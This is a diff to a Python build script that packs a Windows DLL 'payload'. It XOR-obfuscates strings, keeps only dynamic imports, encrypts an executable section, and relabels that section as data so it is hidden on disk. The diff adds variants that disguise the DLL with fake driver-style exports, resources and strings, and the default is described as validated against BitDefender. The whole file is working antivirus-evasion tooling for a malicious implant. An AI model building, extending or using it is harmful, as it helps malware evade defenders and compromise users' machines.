@@ -5,22 +5,34 @@ Pipeline:
   1. transform  XOR-encode every string literal in payload/payload.c and
                 rewrite it as an SDEC(...) call (runtime decode into rotating
                 static buffers). Output: payload/payload.obf.c
-  2. compile    MinGW gcc, -nostdlib, entry point = DllMain. The plaintext
-                stub (.text) holds only the self-decrypt logic; the payload
-                lives in the .dat2 section.
-  3. demote     (optional) flip .dat2 from executable to plain data in the
-                section header, so on disk it is just a high-entropy data
+  2. compile    MinGW gcc, -nostdlib, entry point = DllMain.
+  3. demote     (packed flavors) flip .dat2 from executable to plain data in
+                the section header, so on disk it is just a high-entropy data
                 section (the stub re-protects it before jumping).
-  4. encrypt    XOR the .dat2 section bytes with a xorshift32 stream (same
-                stream the stub replays at load) and fix the PE checksum.
+  4. encrypt    (packed flavors) XOR the .dat2 section bytes with a xorshift32
+                stream (same stream the stub replays at load) and fix the PE
+                checksum.
 
-After this, the on-disk DLL contains:
-  - import table: kernel32!LoadLibraryA / GetProcAddress / VirtualProtect only
+Flavors (--variant):
+  packed       encrypted .dat2 section, demoted to data flags (v1.4 layout)
+  packed-x     encrypted .dat2 section, left executable (no flag demote)
+  plain        no section encryption at all: payload in plain .text, dynamic
+               imports + obfuscated strings only (no packing signals)
+  full         packed + benign driver-style exports + version/manifest
+               resources + plaintext driver-like string table (DEFAULT; this
+               layout is validated against BitDefender)
+  plain-full   plain + the same exports/resources/padding
+
+After building, the packed flavors contain:
+  - import table: kernel32!LoadLibraryA / GetProcAddress (/ VirtualProtect)
   - no plaintext payload strings or API names (all SDEC-encoded)
   - the payload code encrypted inside .dat2
+The plain flavors contain no encrypted section at all (normal section layout).
 
 Usage:
-  python3 payload_build.py [--gcc x86_64-w64-mingw32-gcc] [--no-demote]
+  python3 payload_build.py [--gcc x86_64-w64-mingw32-gcc]
+                           [--variant packed|packed-x|plain|full|plain-full]
+                           [--out path] [--no-demote]
 """
 import os
 import re
@@ -30,6 +42,8 @@ import sys
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 SRC = os.path.join(HERE, 'payload', 'payload.c')
+PAD = os.path.join(HERE, 'payload', 'pad.c')
+RC = os.path.join(HERE, 'payload', 'version.rc')
 OBF = os.path.join(HERE, 'payload', 'payload.obf.c')
 DLL = os.path.join(HERE, 'payload', 'payload.dll')
 
@@ -37,6 +51,10 @@ SECTION = b'.dat2'
 SEED = 0x5EEDC0DE
 SLOTS = 8
 LITERAL_RE = re.compile(r'"(?:\\.|[^"\\])*"')
+
+ENCRYPTED_VARIANTS = ('packed', 'packed-x', 'full')
+DEMOTE_VARIANTS = ('packed', 'full')
+EXPORT_VARIANTS = ('full', 'plain-full')
 
 
 def c_unescape(s):
@@ -90,16 +108,31 @@ def transform():
     print('[+] string transform: %d literals -> SDEC() -> %s' % (idx, OBF))
 
 
-def compile_payload(gcc='x86_64-w64-mingw32-gcc'):
+def compile_payload(gcc='x86_64-w64-mingw32-gcc', windres='x86_64-w64-mingw32-windres',
+                    variant='packed', out=DLL):
+    encrypted = variant in ENCRYPTED_VARIANTS
+    exports = variant in EXPORT_VARIANTS
+
+    defines = ['-DPAYSEC_ENCRYPTED'] if encrypted else ['-DPAYSEC=']
+    objs = [OBF]
+    if exports:
+        defines += ['-DPAYSEC_EXPORTS']
+        rc_o = os.path.join(HERE, 'payload', 'version.o')
+        subprocess.run([windres, RC, rc_o], check=True)
+        subprocess.run([gcc, '-c', '-fno-builtin', '-Os', '-o',
+                        os.path.join(HERE, 'payload', 'pad.o'), PAD], check=True)
+        objs += [rc_o, os.path.join(HERE, 'payload', 'pad.o')]
+
     cmd = [gcc, '-shared', '-nostdlib', '-fno-builtin', '-mno-stack-arg-probe',
-           '-Os', '-s', '-o', DLL, OBF, '-lkernel32', '-lgcc', '-Wl,-e,DllMain']
-    print('[+] compiling: %s' % ' '.join(cmd))
+           '-Os', '-s', '-o', out] + objs + defines + \
+          ['-lkernel32', '-lgcc', '-Wl,-e,DllMain']
+    print('[+] compiling (%s): %s' % (variant, ' '.join(cmd)))
     subprocess.run(cmd, check=True)
 
 
-def demote_section(objcopy='objcopy'):
+def demote_section(objcopy='objcopy', path=DLL):
     """Flip .dat2 from code to data characteristics in the PE header."""
-    cmd = [objcopy, '--set-section-flags', SECTION.decode() + '=alloc,load,readonly,data', DLL]
+    cmd = [objcopy, '--set-section-flags', SECTION.decode() + '=alloc,load,readonly,data', path]
     print('[+] demoting section flags: %s' % ' '.join(cmd))
     subprocess.run(cmd, check=True)
 
@@ -167,23 +200,43 @@ def encrypt_section(path=DLL, section=SECTION, seed=SEED):
     raise ValueError('section %s not found in %s' % (section.decode(), path))
 
 
-def build(gcc='x86_64-w64-mingw32-gcc', objcopy='objcopy', demote=True):
+def build(gcc='x86_64-w64-mingw32-gcc', objcopy='objcopy',
+          windres='x86_64-w64-mingw32-windres', variant='full', out=DLL, demote=True):
     transform()
-    compile_payload(gcc)
-    if demote:
-        try:
-            demote_section(objcopy)
-        except (subprocess.CalledProcessError, FileNotFoundError) as e:
-            print('[!] section demote failed (%s) — leaving .dat2 executable (functionally fine)' % e)
-    encrypt_section()
+    compile_payload(gcc, windres, variant, out)
+    if variant in ENCRYPTED_VARIANTS:
+        if demote and variant in DEMOTE_VARIANTS:
+            try:
+                demote_section(objcopy, out)
+            except (subprocess.CalledProcessError, FileNotFoundError) as e:
+                print('[!] section demote failed (%s) — leaving .dat2 executable (functionally fine)' % e)
+        encrypt_section(out)
+    print('[+] built %s (%d bytes, variant %s)' % (out, os.path.getsize(out), variant))
 
 
 if __name__ == '__main__':
     args = sys.argv[1:]
     gcc = 'x86_64-w64-mingw32-gcc'
+    variant = 'full'
+    out = DLL
     demote = True
+
+    def next_of(flag, default=None):
+        if flag in args:
+            i = args.index(flag)
+            return args[i + 1] if i + 1 < len(args) else default
+        return default
+
     if '--gcc' in args:
-        gcc = args[args.index('--gcc') + 1]
+        gcc = next_of('--gcc', gcc)
+    if '--windres' in args:
+        windres = next_of('--windres', 'x86_64-w64-mingw32-windres')
+    if '--variant' in args:
+        variant = next_of('--variant', variant)
+    if '--out' in args:
+        out = next_of('--out', out)
     if '--no-demote' in args:
         demote = False
-    build(gcc=gcc, demote=demote)
+    if variant not in ('packed', 'packed-x', 'plain', 'full', 'plain-full'):
+        raise SystemExit('[!] unknown variant %r (packed, packed-x, plain, full, plain-full)' % variant)
+    build(gcc=gcc, windres=windres, variant=variant, out=out, demote=demote)
